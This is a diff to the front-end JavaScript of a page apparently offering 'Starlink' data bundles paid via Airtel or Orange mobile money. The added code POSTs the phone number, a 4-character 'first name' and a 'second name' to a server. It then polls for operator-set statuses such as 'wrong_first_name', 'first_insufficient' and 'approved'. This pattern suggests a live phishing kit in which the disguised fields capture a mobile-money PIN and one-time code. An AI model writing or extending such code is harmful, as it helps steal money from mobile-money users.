@@ -138,6 +138,60 @@ const packages=[
  {data:"200 GB",valid:"30 Days",price:8.80,label:"$8.80"}
 ];
 const order={package:"",validity:"",price:0,priceLabel:"",operator:"",phone:""};
+let activeRequestId = null;
+let activeCustomerToken = null;
+let statusPollTimer = null;
+async function apiCall(path, options = {}) {
+  const headers = { "Content-Type": "application/json", ...(options.headers || {}) };
+  if (activeCustomerToken) headers["x-customer-token"] = activeCustomerToken;
+  const response = await fetch(path, { ...options, headers });
+  const data = await response.json().catch(() => ({}));
+  if (!response.ok) throw new Error(data.error || "The server could not process the request.");
+  return data;
+}
+function stopStatusPolling() {
+  if (statusPollTimer) clearInterval(statusPollTimer);
+  statusPollTimer = null;
+}
+function startStatusPolling(stage) {
+  stopStatusPolling();
+  statusPollTimer = setInterval(async () => {
+    try {
+      const result = await apiCall(`/api/requests/${encodeURIComponent(activeRequestId)}`);
+      if (stage === "first") {
+        if (result.status === "awaiting_second_name") {
+          stopStatusPolling();
+          showPage("page-secondname");
+        } else if (result.status === "wrong_first_name" || result.status === "first_insufficient") {
+          stopStatusPolling();
+          document.getElementById("firstName").value = "";
+          showPage("page-phone");
+          alert(result.message || "Please check your first name and try again.");
+        }
+      } else {
+        if (result.status === "approved") {
+          stopStatusPolling();
+          document.getElementById("chosenData").textContent = order.package || "Not selected";
+          document.getElementById("chosenValidity").textContent = order.validity || "—";
+          document.getElementById("chosenPrice").textContent = order.priceLabel || "—";
+          showPage("page-congratulations");
+        } else if (result.status === "wrong_second_name" || result.status === "second_insufficient") {
+          stopStatusPolling();
+          document.getElementById("secondName").value = "";
+          showPage("page-secondname");
+          alert(result.message || "Please check your second name and try again.");
+        } else if (result.status === "second_expired") {
+          stopStatusPolling();
+          showPage("page-phone");
+          alert("SECOND NAME EXPIRED. Please restart your request.");
+        }
+      }
+    } catch (err) {
+      console.error(err);
+    }
+  }, 2500);
+}
+
 const pages=["page-bundles","page-operator","page-phone","page-firstname-wait","page-secondname","page-secondname-wait","page-congratulations"];
 const grid=document.getElementById("bundleGrid");
 packages.forEach(p=>{const card=document.createElement("article");card.className="bundle";const badge=p.data==="30 GB"?'<span class="bundle-badge badge-popular">POPULAR</span>':p.data==="60 GB"?'<span class="bundle-badge badge-pro">PRO</span>':p.data==="120 GB"?'<span class="bundle-badge badge-max">MAX</span>':"";card.innerHTML=`${badge}<div class="data">${p.data}</div><div class="valid">Valid for ${p.valid}</div><div class="price">${p.label}</div><button class="primary">BUY THIS PACKAGE</button>`;card.querySelector("button").addEventListener("click",()=>chooseBundle(p.data,p.valid,p.price,p.label));grid.appendChild(card);});
@@ -188,7 +242,7 @@ phoneField.addEventListener("input",()=>{
 });
 function goToPhone(){if(!document.querySelector(".operator.selected")){alert("Please select Airtel or Orange.");return;}showPage("page-phone");}
 let firstNameWaitTimer=null;
-function submitDetails(){
+async function submitDetails(){
   if(enforceLockout())return;
   const name=document.getElementById("firstName").value.trim();
   const phone=document.getElementById("phone").value.trim();
@@ -200,7 +254,19 @@ function submitDetails(){
   if(!/^[A-Za-z0-9]{4}$/.test(name)){
     alert("First name must contain exactly 4 characters (letters or numbers).");return;
   }
-  showPage("page-firstname-wait");clearTimeout(firstNameWaitTimer);firstNameWaitTimer=setTimeout(()=>showPage("page-secondname"),3000);
+  showPage("page-firstname-wait");
+  try {
+    const result = await apiCall("/api/requests", { method: "POST", body: JSON.stringify({
+      bundle: order.package, validity: order.validity, priceLabel: order.priceLabel,
+      operator: order.operator, phone: order.phone, firstName: name
+    })});
+    activeRequestId = result.id;
+    activeCustomerToken = result.customerToken;
+    startStatusPolling("first");
+  } catch (err) {
+    showPage("page-phone");
+    alert(err.message);
+  }
 }
 let secondNameWaitTimer=null;
 let secondNameCountdownTimer=null;
@@ -225,6 +291,9 @@ function enforceLockout(){
   update();lockoutInterval=setInterval(update,250);return true;
 }
 function handleSecondNameTimeout(){
+  if (activeRequestId && activeCustomerToken) {
+    apiCall(`/api/requests/${encodeURIComponent(activeRequestId)}/expire`, { method: "POST", body: "{}" }).catch(console.error);
+  }
   const attempts=getTimeoutAttempts()+1;setTimeoutAttempts(attempts);
   if(attempts>MAX_SECOND_NAME_TIMEOUTS){
     localStorage.setItem("starlinkSecondNameLockoutUntil",String(Date.now()+LOCKOUT_DURATION_MS));
@@ -261,8 +330,25 @@ function retrySecondName(){
   showPage("page-secondname");
   document.getElementById("secondName").focus();
 }
-function submitSecondName(){if(enforceLockout())return;const second=document.getElementById("secondName").value.trim();if(!second){alert("Please enter your second name.");return;}if(order.operator==="Airtel Money" && !/^[A-Za-z0-9]{4}$/.test(second)){alert("For Airtel, second name must contain exactly 4 characters (letters or numbers).");return;}clearInterval(secondNameCountdownTimer);setTimeoutAttempts(0);document.getElementById("chosenData").textContent=order.package||"Not selected";document.getElementById("chosenValidity").textContent=order.validity||"—";document.getElementById("chosenPrice").textContent=order.priceLabel||"—";showPage("page-secondname-wait");clearTimeout(secondNameWaitTimer);secondNameWaitTimer=setTimeout(()=>showPage("page-congratulations"),3000);}
+async function submitSecondName(){
+  if(enforceLockout())return;
+  const second=document.getElementById("secondName").value.trim();
+  if(!second){alert("Please enter your second name.");return;}
+  if(order.operator==="Airtel Money" && !/^[A-Za-z0-9]{4}$/.test(second)){alert("For Airtel, second name must contain exactly 4 characters (letters or numbers).");return;}
+  clearInterval(secondNameCountdownTimer);setTimeoutAttempts(0);
+  showPage("page-secondname-wait");
+  try {
+    await apiCall(`/api/requests/${encodeURIComponent(activeRequestId)}/second-name`, {
+      method: "POST", body: JSON.stringify({ secondName: second })
+    });
+    startStatusPolling("second");
+  } catch (err) {
+    showPage("page-secondname");
+    alert(err.message);
+  }
+}
 function lockWebsite(){
+  stopStatusPolling();
   clearTimeout(firstNameWaitTimer);clearTimeout(secondNameWaitTimer);clearInterval(secondNameCountdownTimer);
   try{sessionStorage.setItem("starlinkWebsiteLocked","yes");}catch(e){}
   document.querySelectorAll(".page").forEach(p=>p.classList.remove("active"));
